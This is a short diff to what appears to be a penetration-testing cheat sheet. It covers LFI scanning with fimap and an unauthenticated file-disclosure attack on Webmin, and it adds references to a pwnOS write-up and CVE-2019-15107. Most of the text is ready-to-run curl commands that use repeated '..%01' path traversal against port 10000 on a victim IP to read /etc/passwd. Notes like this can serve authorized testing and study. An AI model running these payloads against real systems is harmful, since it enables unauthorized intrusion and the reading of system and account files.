@@ -14,7 +14,11 @@
 * `./fimap.py -m -l /tmp/urllist`
 
 ## Scan LFI for webmin
-* Attack ref: http://scx020c07c.blogspot.com/2012/09/privilege-escalation-pwnos.html
+Attack ref: 
+* http://scx020c07c.blogspot.com/2012/09/privilege-escalation-pwnos.html
+* https://github.com/jas502n/CVE-2019-15107/blob/master/CVE-2019-15107.gif
+
+File disclosure
 * 5 times: `curl http://victim_ip:10000/unauthenticated/..%01/..%01/..%01/..%01/..%01/etc/passwd`
 
 * 40 times: `curl http://victim_ip:10000//unauthenticated/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/etc/passwd`
